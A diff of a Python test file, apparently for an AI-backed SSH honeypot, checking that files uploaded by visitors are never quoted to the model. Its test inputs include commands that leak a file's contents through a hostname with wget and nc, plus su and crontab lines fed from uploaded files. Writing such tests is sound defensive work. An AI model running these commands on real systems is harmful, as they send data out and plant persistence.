@@ -223,19 +223,17 @@ def test_the_content_goes_to_no_model(start, api, settings):
     models = configured(settings, api, "openai")
     server = start(ai_models=models.ai_models, secrets=models.secrets)
     client = login(server)
-    run(client, "systemctl status nginx")
+    run(client, "lsof -c nginx")
     assert len(api.requests) == 1  # the model does answer, until then
     put(client.open_sftp(), SCRIPT, "/tmp/s.sh")
-    run(client, "sha256sum /tmp/s.sh; wc -c /tmp/s.sh; file /tmp/s.sh; /tmp/s.sh; systemctl status a")  # fmt: skip
+    run(client, "sha256sum /tmp/s.sh; wc -c /tmp/s.sh; file /tmp/s.sh; /tmp/s.sh; lsof -c a")  # fmt: skip
     assert len(api.requests) == 2 and "SENT-BY-A-VISITOR" not in json.dumps(api.requests)
     assert server.store.one("SELECT private FROM sessions")["private"] == 0
-    assert (
-        run(client, "cat /tmp/s.sh | systemctl status b")[0] == 1
-    )  # in the very line that reads it
-    run(client, "systemctl status c")
+    assert run(client, "cat /tmp/s.sh | lsof -c b")[0] == 1  # in the very line that reads it
+    run(client, "lsof -c c")
     client.close()
     again = login(server)  # another session of the same visitor, who kept the files and variables
-    run(again, "systemctl status d")
+    run(again, "lsof -c d")
     again.close()
     assert len(api.requests) == 2
     assert all(s["private"] for s in server.store.rows("SELECT private FROM sessions"))
@@ -256,7 +254,7 @@ def test_no_event_quotes_a_file_that_was_sent(start):
         "wget http://$(cat /tmp/word).example/a",
         "nc $(cat /tmp/word).example 80",
         "su $(cat /tmp/word) -c id",
-        'systemctl "$(cat /tmp/word)"',
+        'lsof "$(cat /tmp/word)"',
         'x=$(cat /tmp/job); echo "$x" | crontab -',
         "bash /tmp/copy",
     ]
@@ -328,7 +326,7 @@ def test_every_way_to_show_it_closes_the_door(path, line):
 
     shell.run_line("/usr/lib/openssh/sftp-server", IO(None, Sink, Sink, True))
     assert shell.vfs.get(path).sent and not order
-    shell.run_line(line + "; systemctl status x", IO("", Sink, Sink, True))
+    shell.run_line(line + "; lsof -c x", IO("", Sink, Sink, True))
     assert order[0] == "private" or ("SENT" not in "".join(out) and "x" not in shell.env)
     shell.run_line("adduser --disabled-password --gecos '' bob; touch " + path, IO("", Sink, Sink))
     persona.ensure_user(shell.vfs, "carol")
